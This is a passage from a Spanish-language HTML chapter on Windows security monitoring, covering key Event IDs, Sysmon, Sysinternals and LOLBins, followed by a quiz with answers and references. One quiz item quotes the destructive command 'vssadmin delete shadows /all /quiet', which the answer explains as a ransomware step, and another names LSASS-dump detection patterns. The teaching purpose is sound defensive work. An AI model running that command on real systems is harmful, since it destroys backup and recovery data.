+<li>Event IDs clave: <strong>4624/4625</strong> (con <em>Logon Type</em> y <em>SubStatus</em>), <strong>4672</strong>, <strong>4688</strong>, <strong>4697/7045</strong>, <strong>4698</strong>, <strong>4720</strong>, <strong>4728/4732/4756</strong>, <strong>4768/4769/4776</strong>, <strong>1102</strong>, <strong>4104</strong>.</li>
+<li><strong>Sysmon</strong> (1, 3, 7, 8, 10, 11, 13, 22…) es la telemetría de referencia en Windows.</li>
+<li><strong>PowerShell</strong> (<code>Get-WinEvent -FilterHashtable</code>, <code>Get-CimInstance</code>) y <strong>Sysinternals</strong> (Process Explorer, Autoruns, Procmon) son tus herramientas diarias.</li>
+<li>Los atacantes «viven del terreno» con <strong>LOLBins</strong>: se detectan por contexto y comportamiento.</li>
+</ul>
+<h2 id="autoevaluacion">Autoevaluación</h2>
+<ol>
+<li>Ves dos procesos <code>lsass.exe</code>, uno en <code>C:\Windows\Temp</code>. ¿Qué piensas?</li>
+<li>¿Qué <em>Logon Type</em> tiene un acceso por RDP? ¿Y un acceso a una carpeta compartida?</li>
+<li>Un 4625 con <em>SubStatus</em> <code>0xC0000064</code> repetido con cientos de nombres distintos desde la misma IP. ¿Qué está pasando?</li>
+<li>¿Qué evento Sysmon usarías para detectar un volcado de memoria de LSASS?</li>
+<li>¿Por qué hay que desinstalar PowerShell v2?</li>
+<li>¿Qué hace <code>vssadmin delete shadows /all /quiet</code> y por qué es una alarma roja?</li>
+<li>¿Qué herramienta de Sysinternals usarías para buscar todos los mecanismos de persistencia de un equipo?</li>
+</ol>
+<details>
+<summary><strong>Soluciones</strong></summary><ol>
+<li>Que el segundo es un impostor (<em>masquerading</em>): <code>lsass.exe</code> legítimo es único y está en <code>System32</code>. Investigar y aislar.</li>
+<li>RDP: tipo <strong>10</strong>. Carpeta compartida: tipo <strong>3</strong>.</li>
+<li>Enumeración de usuarios / fuerza bruta con nombres de usuario inexistentes (<code>0xC0000064</code> = el usuario no existe).</li>
+<li><strong>Sysmon 10</strong> (ProcessAccess) con <code>TargetImage</code> = <code>lsass.exe</code> y permisos de acceso sospechosos (p. ej., <code>0x1010</code>, <code>0x1FFFFF</code>).</li>
+<li>Porque no soporta AMSI ni el registro de bloques de script: permite ejecutar PowerShell sin dejar rastro ni inspección.</li>
+<li>Borra todas las instantáneas de volumen (copias de seguridad locales de Windows) para impedir la recuperación: es un paso típico justo antes de que el ransomware cifre (T1490).</li>
+<li><strong>Autoruns</strong>.</li>
+</ol>
+</details><h2 id="referencias">Referencias</h2>
+<ul>
+<li>SANS, póster <em>Hunt Evil</em> y <em>Windows Forensic Analysis</em>.</li>
+<li>Microsoft Learn, <em>Audit Policy Recommendations</em> y <em>Events to Monitor</em> (Appendix L).</li>
+<li>Sysinternals: <a href="https://learn.microsoft.com/sysinternals">https://learn.microsoft.com/sysinternals</a> · Sysmon config de SwiftOnSecurity y Olaf Hartong.</li>
+<li>LOLBAS Project: <a href="https://lolbas-project.github.io">https://lolbas-project.github.io</a></li>
+<li>Ultimate Windows Security, <em>Windows Security Log Encyclopedia</em>: <a href="https://www.ultimatewindowssecurity.com/securitylog/encyclopedia/">https://www.ultimatewindowssecurity.com/securitylog/encyclopedia/</a></li>
+<li>Mark Russinovich, Pavel Yosifovich et al., <em>Windows Internals</em> (7.ª ed.).</li>
+</ul>
+
+    <nav class="anterior-siguiente" aria-label="Capítulos">
+      <a href="08-bastionado-linux.html"><small>← Anterior</small>Capítulo 8. Bastionado y monitorización de Linux</a>
+      <a class="sig" href="10-bastionado-windows.html"><small>Siguiente →</small>Capítulo 10. Bastionado de Windows</a>
+    </nav>
+  </main>
+  <aside class="en-pagina" aria-label="En esta página"><h4>En esta página</h4><a href="#lo-que-aprenderas">Lo que aprenderás</a><a href="#91-conoce-lo-normal-para-encontrar-el-mal">9.1 «Conoce lo normal para encontrar el mal»</a><a href="#92-cuentas-sid-tokens-y-uac">9.2 Cuentas, SID, tokens y UAC</a><a href="#93-el-registro-de-windows">9.3 El Registro de Windows</a><a href="#94-los-registros-de-eventos-event-logs">9.4 Los registros de eventos (Event Logs)</a><a href="#95-sysmon-en-profundidad">9.5 Sysmon en profundidad</a><a href="#96-powershell-para-defensores">9.6 PowerShell para defensores</a><a href="#97-sysinternals-la-caja-de-herramientas-del-analista">9.7 Sysinternals: la caja de herramientas del analista</a><a href="#98-lolbins-el-atacante-usa-tus-herramientas">9.8 LOLBins: el atacante usa tus herramientas</a><a href="#99-practica-integrada">9.9 Práctica integrada</a><a href="#resumen">Resumen</a><a href="#autoevaluacion">Autoevaluación</a><a href="#referencias">Referencias</a></aside>
+</div>
+
+<div class="visor" onclick="this.classList.remove('abierto')"><img alt=""></div>
+<script src="../assets/vendor/mermaid.min.js"></script>
+<script src="../assets/js/libro.js"></script>
+</body></html>
